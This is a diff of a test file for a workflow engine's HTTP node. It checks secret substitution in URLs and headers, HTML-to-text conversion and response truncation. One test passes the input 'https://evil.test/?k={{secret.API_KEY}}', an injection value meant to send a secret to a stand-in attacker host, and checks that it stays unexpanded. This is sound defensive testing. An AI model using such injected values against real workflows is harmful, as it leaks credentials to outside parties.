@@ -44,6 +44,7 @@ describe("HTTP node", () => {
       ],
       [edge("t", "h")],
     );
+
     await runWorkflow(workflow, "", r.emit, signal());
     expect(String(fetchMock.mock.calls[0][0])).toBe("https://api.test/?key=s3cret-value");
     expect((fetchMock.mock.calls[0][1]!.headers as Record<string, string>)["X-Key"]).toBe("s3cret-value");
@@ -70,9 +71,11 @@ describe("HTTP node", () => {
       ],
       [edge("t", "h")],
     );
+
     await runWorkflow(workflow, "https://evil.test/?k={{secret.API_KEY}}", r.emit, signal());
     const [url, init] = fetchMock.mock.calls[0];
     expect(String(url)).toBe("https://evil.test/?k={{secret.API_KEY}}");
+
     const headers = init!.headers as Record<string, string>;
     expect(headers["X-From"]).toBe("https://evil.test/?k={{secret.API_KEY}}");
     expect(headers["X-Key"]).toBe("s3cret-value");
@@ -92,6 +95,7 @@ describe("HTTP node", () => {
       ],
       [edge("t", "h")],
     );
+
     await runWorkflow(workflow, "", r.emit, signal());
     expect((fetchMock.mock.calls[0][1]!.headers as Record<string, string>)["X-Key"]).toBe('a"b\\c');
     delete process.env.SECRET_API_KEY;
@@ -119,6 +123,7 @@ it("converts HTML responses to text when asked", async () => {
     .mockResolvedValue(
       new Response("<html><title>T</title><p>Body</p></html>", { headers: { "content-type": "text/html" } }),
     );
+
   const r = recorder();
   const workflow = makeWorkflow(
     [node("t", "trigger"), node("h", "http", { url: "https://x.test", extractText: true }), node("o", "output")],
@@ -138,6 +143,7 @@ it("marks HTTP responses that were too long as cut", async () => {
     r.emit,
     signal(),
   );
+
   const end = r.events.find((e) => e.type === "node-end" && e.nodeId === "h") as unknown as {
     output: string;
     meta: Record<string, unknown>;
